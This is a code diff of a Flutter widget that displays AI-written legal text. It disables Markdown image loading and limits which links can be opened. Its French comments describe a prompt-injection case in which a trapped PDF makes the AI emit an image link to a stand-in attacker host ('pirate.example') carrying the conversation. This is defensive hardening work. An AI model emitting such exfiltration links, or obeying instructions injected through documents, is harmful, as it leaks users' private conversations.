@@ -127,6 +127,11 @@ class TexteJuridique extends StatelessWidget {
     final p = TextStyle(color: fx.texteDoux, fontSize: 15, height: 1.7);
     return MarkdownBody(
       data: texte,
+      // Jamais d'image chargée depuis le texte de l'IA : une image s'affiche sans clic, donc
+      // le navigateur irait chercher son adresse tout seul. Un PDF piégé pouvait faire écrire
+      // ![](https://pirate.example/?d=<la conversation>) et l'affichage suffisait à l'envoyer.
+      // On montre seulement sa description.
+      imageBuilder: (_, _, alt) => Text(alt ?? '', style: p),
       onTapLink: (_, href, _) {
         // Le texte vient de l'IA, qui peut être manipulée (injection de prompt) : on
         // n'ouvre que les liens web et mail. Un lien « javascript: » ou « data: »
